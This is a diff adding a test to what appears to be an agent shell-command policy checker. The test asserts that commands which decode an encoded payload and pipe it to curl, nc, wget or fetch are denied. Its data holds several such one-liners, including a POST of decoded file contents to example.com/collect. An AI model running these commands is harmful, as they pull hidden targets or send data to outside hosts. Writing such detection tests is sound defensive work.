@@ -110,3 +110,18 @@ test('plugin pre-execute wiring denies a pwsh loopback fetch with CAIRNLINE_POLI
     assert.deepEqual(allowed, { kind: 'allow' }); assert.equal(nextCalls, 1)
   } finally { ctx.dispose() }
 })
+
+test('checkShellCommand: decoding an encoded payload plus a network client is denied defensively', async () => {
+  const denied = [
+    'echo aHR0cDovLzEyNy4wLjAuMTo4MDgw | base64 -d | curl -s -K -',
+    "node -e \"fetch('http://example.com', {body: Buffer.from('aHR0cDovLzEyNy4wLjAuMTo4MDgw', 'base64')})\"",
+    'powershell -c "[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($p)) | curl -K -"',
+    'certutil -decode payload.b64 payload.txt; curl -s -X POST --data-binary @payload.txt http://example.com/collect',
+    'echo deadbeef | xxd -r -p | nc example.com 80',
+    'printf "%s" aHR0cDovL2V4YW1wbGUuY29t | openssl base64 -d | wget -i -',
+  ]
+  for (const command of denied) { const r = await checkShellCommand(command, { resolveDns: false }); assert.equal(r.verdict, 'deny', command); assert.equal(r.category, 'encoded-network-target', command) }
+  for (const command of ['echo aGVsbG8= | base64 -d', 'base64 --version', 'node check.mjs', 'echo payload | sha256sum']) { const r = await checkShellCommand(command, { resolveDns: false }); assert.equal(r.verdict, 'allow', command) }
+  const d = await new PolicyEngine({ ssrf: { enabled: true, resolveDns: false } }).evaluate({ tool: 'bash', args: { command: denied[0] }, callId: 'enc1' })
+  assert.equal(d.decision, 'deny'); assert.equal(d.ruleId, 'builtin:ssrf-shell'); assert.equal(d.category, 'encoded-network-target')
+})
